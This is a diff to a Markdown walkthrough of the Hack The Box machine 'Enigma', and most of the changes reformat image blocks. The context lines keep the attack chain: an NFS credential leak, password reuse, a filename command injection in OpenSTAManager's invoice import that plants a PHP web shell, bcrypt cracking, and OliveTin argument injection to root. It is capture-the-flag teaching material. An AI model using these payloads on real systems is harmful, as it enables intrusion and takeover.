@@ -85,11 +85,9 @@ Export list for 10.129.239.191:
 > [!NOTE]
 > HTB assigns a fresh address to each deployment, so the address above is the one this run was performed against; substitute the value shown in your own instance. The address initially handed to this attempt was filtered and did not answer ICMP, and the reachable instance with the matching Enigma fingerprint is the one every command below targets.
 
-<p align="center">
-  <img src="images/01_nfs_showmount.png" width="1100" alt="NFS export listing, mounted onboarding share, and PDF credentials">
-  <br>
-  <sub><i>Terminal: the wildcard NFS export exposes the onboarding share and its PDF credentials before any web interaction.</i></sub>
-</p>
+![NFS export listing, mounted onboarding share, and PDF credentials](images/01_nfs_showmount.png)
+
+*Terminal: the wildcard NFS export exposes the onboarding share and its PDF credentials before any web interaction.*
 
 The wildcard export made the NFS share the entry point and postponed the web applications until the leaked document gave me a reason to open them.
 
@@ -134,11 +132,9 @@ The PDF is an onboarding letter for Kevin Mitchell in Operations, dated 2024-03-
 
 The letter tells Kevin to change his password on first login, which is a detail worth remembering once the same password shows up on another account. The wildcard export is the actual vulnerability here. The leaked password is only useful because `/srv/nfs/onboarding` is readable by any client that can reach the NFS service; restricting the export to onboarding-workstation IPs would have killed this path.
 
-<p align="center">
-  <img src="images/02_onboarding_pdf.png" width="1100" alt="New Employee Access PDF showing kevin webmail credentials">
-  <br>
-  <sub><i>Browser: the onboarding PDF provides the mail URL and the starter credential for kevin.</i></sub>
-</p>
+![New Employee Access PDF showing kevin webmail credentials](images/02_onboarding_pdf.png)
+
+*Browser: the onboarding PDF provides the mail URL and the starter credential for kevin.*
 
 With a username, password, and webmail URL in hand, I moved from the file share to the mail service.
 
@@ -152,11 +148,9 @@ echo "10.129.239.191 mail001.enigma.htb" | sudo tee -a /etc/hosts
 
 The webmail front end is a stock Roundcube login at `http://mail001.enigma.htb`.
 
-<p align="center">
-  <img src="images/03_roundcube_login.png" width="1100" alt="Roundcube Webmail login page at mail001.enigma.htb">
-  <br>
-  <sub><i>Browser: the Roundcube login page exposed on the mail vhost.</i></sub>
-</p>
+![Roundcube Webmail login page at mail001.enigma.htb](images/03_roundcube_login.png)
+
+*Browser: the Roundcube login page exposed on the mail vhost.*
 
 I signed in as `kevin:Enigma2024!`. For repeatable terminal evidence I pulled the same inbox over IMAPS on 993.
 
@@ -171,19 +165,15 @@ EOF
 
 Kevin's inbox holds a single message, a welcome email from `sarah@enigma.htb`.
 
-<p align="center">
-  <img src="images/04_kevin_inbox.png" width="1100" alt="Kevin Roundcube inbox showing one welcome email from sarah at enigma dot htb">
-  <br>
-  <sub><i>Browser: kevin's Roundcube inbox after the onboarding password worked.</i></sub>
-</p>
+![Kevin Roundcube inbox showing one welcome email from sarah at enigma dot htb](images/04_kevin_inbox.png)
+
+*Browser: kevin's Roundcube inbox after the onboarding password worked.*
 
 Sarah introduces herself as the Accounts contact for onboarding and says Kevin's access details are still being finalized by IT.
 
-<p align="center">
-  <img src="images/05_kevin_welcome_email.png" width="1100" alt="Kevin welcome email from sarah at enigma dot htb">
-  <br>
-  <sub><i>Browser: the welcome email names Sarah in Accounts as kevin's onboarding contact.</i></sub>
-</p>
+![Kevin welcome email from sarah at enigma dot htb](images/05_kevin_welcome_email.png)
+
+*Browser: the welcome email names Sarah in Accounts as kevin's onboarding contact.*
 
 The mail names Sarah and gives her address, but it includes no password; the useful finding is that the onboarding password looks like a reusable pattern. The obvious test was whether `sarah` shared Kevin's onboarding password.
 
@@ -198,11 +188,9 @@ EOF
 
 That login succeeded, confirming password reuse across the two accounts. Sarah's inbox contains one message from IT Support.
 
-<p align="center">
-  <img src="images/06_sarah_inbox.png" width="1100" alt="Sarah Roundcube inbox accessed with the reused kevin password">
-  <br>
-  <sub><i>Browser: sarah's inbox opened with kevin's onboarding password, confirming reuse.</i></sub>
-</p>
+![Sarah Roundcube inbox accessed with the reused kevin password](images/06_sarah_inbox.png)
+
+*Browser: sarah's inbox opened with kevin's onboarding password, confirming reuse.*
 
 > Hi Sarah,
 >
@@ -220,11 +208,9 @@ That login succeeded, confirming password reuse across the two accounts. Sarah's
 
 The shared admin login is the second vulnerability in the chain. IT Support says a dedicated account will come later, then hands Sarah the admin credential for the helpdesk application in the meantime.
 
-<p align="center">
-  <img src="images/07_sarah_it_access_email.png" width="1100" alt="IT Support email to Sarah containing OpenSTAManager admin credentials">
-  <br>
-  <sub><i>Browser: the IT Support email exposes the support vhost and the shared admin credentials.</i></sub>
-</p>
+![IT Support email to Sarah containing OpenSTAManager admin credentials](images/07_sarah_it_access_email.png)
+
+*Browser: the IT Support email exposes the support vhost and the shared admin credentials.*
 
 I added `support_001.enigma.htb` to `/etc/hosts` and moved to the helpdesk application with the admin login.
 
@@ -243,25 +229,19 @@ curl -s -b cookies.txt 'http://support_001.enigma.htb/info.php' | grep -i -m1 ve
 
 The login form is the standard OpenSTAManager sign-in, and the authenticated landing page is the admin dashboard.
 
-<p align="center">
-  <img src="images/08_openstamanager_login.png" width="1100" alt="OpenSTAManager login page at support_001.enigma.htb">
-  <br>
-  <sub><i>Browser: the OpenSTAManager login page on the support vhost.</i></sub>
-</p>
+![OpenSTAManager login page at support_001.enigma.htb](images/08_openstamanager_login.png)
 
-<p align="center">
-  <img src="images/09_openstamanager_dashboard.png" width="1100" alt="OpenSTAManager admin dashboard as admin">
-  <br>
-  <sub><i>Browser: the admin dashboard after signing in with the shared helpdesk credential.</i></sub>
-</p>
+*Browser: the OpenSTAManager login page on the support vhost.*
+
+![OpenSTAManager admin dashboard as admin](images/09_openstamanager_dashboard.png)
+
+*Browser: the admin dashboard after signing in with the shared helpdesk credential.*
 
 The footer and the `info.php` page both report OpenSTAManager `2.9.8`.
 
-<p align="center">
-  <img src="images/10_openstamanager_info_version.png" width="1100" alt="OpenSTAManager info page confirming version 2.9.8">
-  <br>
-  <sub><i>Browser: OpenSTAManager identifies itself as version 2.9.8 on the info page.</i></sub>
-</p>
+![OpenSTAManager info page confirming version 2.9.8](images/10_openstamanager_info_version.png)
+
+*Browser: OpenSTAManager identifies itself as version 2.9.8 on the info page.*
 
 The interesting bug sits in the electronic-invoice import path, in `decodeP7M()`. The function builds an `exec()` call around an `openssl smime` command and concatenates the uploaded `.p7m` filename into that command before it parses the XML inside the file. That ordering is the whole trick: the filename is interpreted by the shell even when the XML payload is garbage. A bogus XML document produces a parser error, while the semicolon-joined command in the filename has already run. The upload response confirmed that sequence, returning `{"id":1}` alongside a parser failure at `src/Util/XML.php` line 51: `Start tag expected, '<' not found`.
 
@@ -285,25 +265,19 @@ built loot/exploit.zip with filename: invoice.p7m";cd files && echo '<?php syste
 
 The filename starts with a legitimate-looking `invoice.p7m`. The double quote after it closes the argument that `exec()` passes to `openssl smime`, the semicolon-separated `cd files && echo '<?php system($_GET["c"]); ?>' > SHELL.php` writes a web shell into the application's `files` directory, and the trailing `echo "` opens a fresh quote so the overall command string stays balanced and the `openssl` invocation still parses. The file content is irrelevant; any bogus XML inside the archive is enough to reach the parser after the filename has fired.
 
-<p align="center">
-  <img src="images/13_terminal_p7m_zip_payload.png" width="1100" alt="Malicious P7M ZIP filename payload and archive listing">
-  <br>
-  <sub><i>Terminal: the archive entry name carries the shell command, and the archive body is only a dummy P7M.</i></sub>
-</p>
+![Malicious P7M ZIP filename payload and archive listing](images/13_terminal_p7m_zip_payload.png)
+
+*Terminal: the archive entry name carries the shell command, and the archive body is only a dummy P7M.*
 
 The UI path is Sales -> Sales invoices -> Importazione FE. The form posts to `/actions.php` with `op=save`, `id_module=14`, and `id_plugin=48`, and the ZIP is sent in the `blob1` file field. That module and plugin pair is the practical detail most summaries leave out, and it is what routes the upload to the electronic-invoice import handler.
 
-<p align="center">
-  <img src="images/11_openstamanager_import_fe.png" width="1100" alt="OpenSTAManager Importazione FE ZIP upload form">
-  <br>
-  <sub><i>Browser: the Importazione FE form accepts a ZIP archive under Sales invoices.</i></sub>
-</p>
+![OpenSTAManager Importazione FE ZIP upload form](images/11_openstamanager_import_fe.png)
 
-<p align="center">
-  <img src="images/12_openstamanager_import_fe_exploit_zip.png" width="1100" alt="Importazione FE form with the malicious exploit.zip selected">
-  <br>
-  <sub><i>Browser: the crafted exploit.zip selected in the Importazione FE upload field.</i></sub>
-</p>
+*Browser: the Importazione FE form accepts a ZIP archive under Sales invoices.*
+
+![Importazione FE form with the malicious exploit.zip selected](images/12_openstamanager_import_fe_exploit_zip.png)
+
+*Browser: the crafted exploit.zip selected in the Importazione FE upload field.*
 
 I repeated the upload with curl using the authenticated session.
 
@@ -381,11 +355,9 @@ hashcat -m 3200 loot/haris.hash --show --potfile-path loot/haris.pot
 $2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC:bestfriends
 ```
 
-<p align="center">
-  <img src="images/15_terminal_hashcat_haris.png" width="1100" alt="Hashcat bcrypt result for haris and SSH permission denied">
-  <br>
-  <sub><i>Terminal: hashcat recovers bestfriends for haris, while SSH rejects password authentication.</i></sub>
-</p>
+![Hashcat bcrypt result for haris and SSH permission denied](images/15_terminal_hashcat_haris.png)
+
+*Terminal: hashcat recovers bestfriends for haris, while SSH rejects password authentication.*
 
 SSH was the obvious next hop, and it failed. The server permits public-key authentication only for this account.
 
@@ -413,11 +385,9 @@ uid=1000(haris) gid=1000(haris) groups=1000(haris),100(users)
 
 An interactive reverse shell as `www-data` would work the same way: catch the connection, then type the haris password at the console and run `su - haris`. The web shell keeps the step reproducible in a single request.
 
-<p align="center">
-  <img src="images/14_terminal_webshell_haris_user_flag.png" width="1100" alt="Web shell running id as www-data then su haris and reading the user flag">
-  <br>
-  <sub><i>Terminal: the web shell switches to haris with the cracked password and reads the user flag.</i></sub>
-</p>
+![Web shell running id as www-data then su haris and reading the user flag](images/14_terminal_webshell_haris_user_flag.png)
+
+*Terminal: the web shell switches to haris with the cracked password and reads the user flag.*
 
 ## 6. OliveTin argument injection to root
 
@@ -441,11 +411,9 @@ LISTEN 0      4096       127.0.0.1:1337        0.0.0.0:*
 
 The instance is OliveTin 3000.10.0, staged under `/opt/OliveTin/OliveTin-linux-amd64`.
 
-<p align="center">
-  <img src="images/16_olivetin_actions.png" width="1100" alt="OliveTin 3000.10.0 Actions web UI showing the Backup Database action">
-  <br>
-  <sub><i>Browser: the OliveTin 3000.10.0 Actions page, including the Backup Database action.</i></sub>
-</p>
+![OliveTin 3000.10.0 Actions web UI showing the Backup Database action](images/16_olivetin_actions.png)
+
+*Browser: the OliveTin 3000.10.0 Actions page, including the Backup Database action.*
 
 Patch-level agility matters here: this version exposes a `backup_database` action whose shell template is built by string interpolation, and the resulting command runs with the privileges of the OliveTin process.
 
@@ -475,11 +443,9 @@ actions:
         default: production
 ```
 
-<p align="center">
-  <img src="images/19_terminal_olivetin_config.png" width="1100" alt="OliveTin config excerpt with the backup_database action and its argument types">
-  <br>
-  <sub><i>Terminal: the OliveTin configuration YAML showing the backup_database action, its schema, and the defaultPermissions block.</i></sub>
-</p>
+![OliveTin config excerpt with the backup_database action and its argument types](images/19_terminal_olivetin_config.png)
+
+*Terminal: the OliveTin configuration YAML showing the backup_database action, its schema, and the defaultPermissions block.*
 
 ### The argument-type gap
 
@@ -493,19 +459,15 @@ That means the value typed into the dialog lands between `'` and `'`. Anything t
 
 The action's arguments are visible in the panel's own dialog.
 
-<p align="center">
-  <img src="images/17_olivetin_backup_database_dialog.png" width="1100" alt="OliveTin Backup Database action arguments dialog with db_user, db_pass, and db_name">
-  <br>
-  <sub><i>Browser: the Backup Database dialog exposes db_user, db_pass, and db_name as free-text fields.</i></sub>
-</p>
+![OliveTin Backup Database action arguments dialog with db_user, db_pass, and db_name](images/17_olivetin_backup_database_dialog.png)
+
+*Browser: the Backup Database dialog exposes db_user, db_pass, and db_name as free-text fields.*
 
 Filling `db_pass` with the breakout string is the whole payload.
 
-<p align="center">
-  <img src="images/18_olivetin_action_injection_payload.png" width="1100" alt="OliveTin dialog with the db_pass injection payload entered">
-  <br>
-  <sub><i>Browser: the breakout payload entered into the unfiltered db_pass field.</i></sub>
-</p>
+![OliveTin dialog with the db_pass injection payload entered](images/18_olivetin_action_injection_payload.png)
+
+*Browser: the breakout payload entered into the unfiltered db_pass field.*
 
 ### The request
 
@@ -548,11 +510,9 @@ uid=33(www-data) gid=33(www-data) euid=0(root) egid=0(root) groups=0(root),33(ww
 <ROOT_FLAG_REDACTED>
 ```
 
-<p align="center">
-  <img src="images/20_terminal_olivetin_root_flag.png" width="1100" alt="OliveTin StartAction tracking id, SUID /bin/bash, root id, and the root flag">
-  <br>
-  <sub><i>Terminal: the StartAction tracking id, the SUID /bin/bash, and the root shell reading root.txt.</i></sub>
-</p>
+![OliveTin StartAction tracking id, SUID /bin/bash, root id, and the root flag](images/20_terminal_olivetin_root_flag.png)
+
+*Terminal: the StartAction tracking id, the SUID /bin/bash, and the root shell reading root.txt.*
 
 **Root flag:** `<ROOT_FLAG_REDACTED>`
 
